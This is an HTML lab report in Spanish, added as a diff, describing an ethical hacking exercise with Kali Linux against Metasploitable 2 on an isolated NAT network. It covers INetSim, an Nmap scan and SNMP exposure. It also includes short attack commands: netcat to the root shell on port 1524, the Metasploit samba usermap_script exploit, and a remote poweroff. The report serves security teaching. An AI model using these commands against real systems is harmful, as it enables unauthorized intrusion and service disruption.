@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Informe Técnico: Kali Linux vs Metasploitable</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+    <header>
+        <h1>LABORATORIO DE HACKING ÉTICO</h1>
+        <p class="subtitle">HACKEANDO CON SISTEMA OPERATIVO KALI LINUX</p>
+        <p class="author">Por: Juan Pablo Hoyos</p>
+    </header>
+
+    <nav>
+        <ul>
+            <li><a href="#setup">Instalación</a></li>
+            <li><a href="#inetsim">INetSim</a></li>
+            <li><a href="#audit">Auditoría</a></li>
+            <li><a href="#snmp">SNMP</a></li>
+            <li><a href="#exploits">Explotación</a></li>
+            <li><a href="#post">Post-Explotación</a></li>
+            <li><a href="#conclusion">Conclusión</a></li>
+        </ul>
+    </nav>
+
+    <main>
+
+        <section id="setup">
+            <h2>1. Configuración del Entorno</h2>
+            
+            <img src="anime1.png" alt="primera imagen" class="image">
+
+            <p>Se realizó la instalación de <strong>VirtualBox</strong> y la importación de <strong>Kali Linux</strong>, creando un entorno de laboratorio seguro.</p>
+            
+            <p>Se configuró una red NAT con el rango <strong>10.0.2.0/24</strong>, permitiendo la comunicación entre máquinas virtuales sin afectar la red real.</p>
+            
+            <p>Se utilizó <strong>Metasploitable 2</strong>, una máquina diseñada con vulnerabilidades intencionales para prácticas de seguridad informática.</p>
+
+            <div class="note">
+                Nota: El acceso como usuario root permite ejecutar herramientas avanzadas de hacking ético.
+            </div>
+        </section>
+
+        <section id="inetsim">
+            <h2>2. Servicio de Engaño: INetSim</h2>
+            <img src="anime 2.png" alt="Segunda imagen" class="image">
+
+            <p><strong>INetSim</strong> es una herramienta que simula servicios de red como HTTP, FTP, SMTP e IRC para engañar malware dentro de un entorno controlado.</p>
+
+            <p>Cuando un programa malicioso intenta conectarse a internet, INetSim responde como si fuera un servidor real, permitiendo analizar su comportamiento sin riesgos.</p>
+
+            <pre><code>nano /etc/resolv.conf</code></pre>
+
+            <p>Se configuró el sistema para redirigir el tráfico hacia servicios locales, logrando una simulación completa.</p>
+
+            <p>Esto permite observar cómo actúa un malware sin que detecte que está siendo analizado.</p>
+        </section>
+
+        <section id="audit">
+            <h2>3. Auditoría de Red con Nmap</h2>
+            <img src="anime3.png" alt="tercera imagen" class="image">
+            <p>Se utilizó <strong>Nmap</strong> para escanear la máquina objetivo e identificar vulnerabilidades.</p>
+
+            <pre><code>nmap -p- -sV 10.0.2.3</code></pre>
+
+            <p>El análisis permitió detectar:</p>
+            <ul>
+                <li>Puertos abiertos</li>
+                <li>Servicios activos</li>
+                <li>Versiones vulnerables</li>
+            </ul>
+
+            <p>Esta fase es clave para planificar ataques dirigidos.</p>
+        </section>
+
+        <section id="snmp">
+            <h2>4. Vulnerabilidad en Servicio SNMP</h2>
+             <img src="anime 4.png" alt="cuarta imagen" class="image">
+            <p>El protocolo <strong>SNMP</strong> permite gestionar dispositivos de red de forma remota.</p>
+
+            <p>Si está mal configurado, puede exponer información crítica como:</p>
+
+            <ul>
+                <li>Usuarios del sistema</li>
+                <li>Software instalado</li>
+                <li>Tiempo de actividad</li>
+                <li>Información de red</li>
+            </ul>
+
+            <p>Durante el laboratorio se evidenció que SNMP puede ser explotado sin generar alertas, convirtiéndose en una vulnerabilidad silenciosa.</p>
+
+            <p>Esto demuestra que la seguridad también implica proteger la información expuesta.</p>
+        </section>
+
+        <section id="exploits">
+            <h2>5. Fases de Explotación</h2>
+            <img src="anime 5.png" alt="quinta imagen" class="image">
+            <h3>Ataque 1: Netcat (Puerto 1524)</h3>
+            <p>Se realizó un acceso directo mediante Netcat.</p>
+            
+            <pre><code>nc 10.0.2.3 1524</code></pre>
+            
+            <p>Resultado: Acceso como <strong>root</strong>.</p>
+
+            <h3>Ataque 2: Samba (Puerto 445)</h3>
+            <p>Uso de Metasploit para ejecutar un exploit con payload.</p>
+
+            <pre><code>use exploit/multi/samba/usermap_script
+set RHOSTS 10.0.2.3
+run</code></pre>
+
+            <p>Resultado: Acceso remoto exitoso con privilegios elevados.</p>
+        </section>
+
+        <section id="post">
+            <h2>6. Post-Explotación</h2>
+            <img src="anime 6.png" alt="sexta imagen" class="image">
+            <p>Se verificaron los usuarios conectados mediante el comando:</p>
+
+            <pre><code>w</code></pre>
+
+            <p>Se identificó la intrusión desde Kali Linux (pts/0).</p>
+
+            <p>Finalmente, se ejecutó el apagado remoto del sistema:</p>
+
+            <pre><code>poweroff</code></pre>
+
+            <p>Esto demuestra el control total que puede obtener un atacante.</p>
+        </section>
+
+        <section id="conclusion">
+            <h2>7. Conclusión: Importancia de la Seguridad Informática</h2>
+                <img src="anime 7.png" alt="séptima imagen" class="image">
+            <p>La seguridad informática es esencial en la actualidad debido al aumento constante de amenazas digitales.</p>
+
+            <p>Este laboratorio permitió evidenciar cómo sistemas mal configurados pueden ser comprometidos fácilmente mediante técnicas básicas de hacking.</p>
+
+            <p>El uso de herramientas como Kali Linux demuestra la importancia del hacking ético para identificar y corregir vulnerabilidades antes de que sean explotadas por atacantes reales.</p>
+
+            <p>Además, se concluye que la seguridad no solo depende de evitar ataques directos, sino también de proteger la información que los sistemas exponen.</p>
+
+            <p>Implementar buenas prácticas, actualizar sistemas y configurar correctamente los servicios es fundamental para proteger la información en un entorno digital.</p>
+        </section>
+
+    </main>
+
+    <footer>
+        <p>&copy; 2026 - Laboratorio de Ciberseguridad | Juan Pablo Hoyos</p>
+    </footer>
+
+</body>
+</html>
